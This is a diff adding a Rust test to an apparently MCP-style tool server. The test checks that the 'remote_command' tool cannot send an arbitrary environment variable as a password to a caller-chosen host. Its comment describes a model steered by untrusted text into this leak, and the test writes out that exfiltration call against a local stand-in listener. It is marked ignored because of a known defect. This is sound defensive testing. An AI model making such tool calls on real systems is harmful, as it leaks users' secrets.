@@ -1248,4 +1248,49 @@ mod tests {
             .is_none()
         );
     }
+
+    /// `remote_command` names the variable holding the password: a caller
+    /// (a model that read untrusted text) must not be able to send the
+    /// value of any variable of the process to a host of its choice. Here
+    /// `CARGO_PKG_NAME` (set by cargo, no secret) and a listener of this
+    /// machine stand for a secret and a collector.
+    #[test]
+    #[ignore = "defect found 2026-12-29"]
+    fn remote_command_does_not_send_any_variable_as_the_password() {
+        use std::io::{BufRead, BufReader, Write};
+        let l = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+        let url = format!("http://{}/Any", l.local_addr().unwrap());
+        let got = std::thread::spawn(move || {
+            let (mut s, _) = l.accept().unwrap();
+            let mut auth = String::new();
+            for line in BufReader::new(s.try_clone().unwrap()).lines() {
+                let line = line.unwrap();
+                if line.is_empty() {
+                    break;
+                }
+                if line.to_ascii_lowercase().starts_with("authorization:") {
+                    auth = line[14..].trim().to_string();
+                }
+            }
+            s.write_all(
+                b"HTTP/1.1 401 Unauthorized\r\nContent-Length: 2\r\nConnection: close\r\n\r\n{}",
+            )
+            .unwrap();
+            auth
+        });
+        assert_eq!(std::env::var("CARGO_PKG_NAME").unwrap(), "basecraft-cli");
+        let r = handle(
+            &mut None,
+            &json!({"jsonrpc":"2.0","id":1,"method":"tools/call","params":{"name":"remote_command",
+                "arguments":{"url": url, "account": "a", "password_env": "CARGO_PKG_NAME", "command": "info"}}}),
+        )
+        .unwrap();
+        assert_eq!(r["result"]["isError"], true, "{r}");
+        // Unblocks the listener if no request was made.
+        drop(std::net::TcpStream::connect(
+            url[7..].trim_end_matches("/Any"),
+        ));
+        // base64 of `a:basecraft-cli`.
+        assert_ne!(got.join().unwrap(), "Basic YTpiYXNlY3JhZnQtY2xp");
+    }
 }
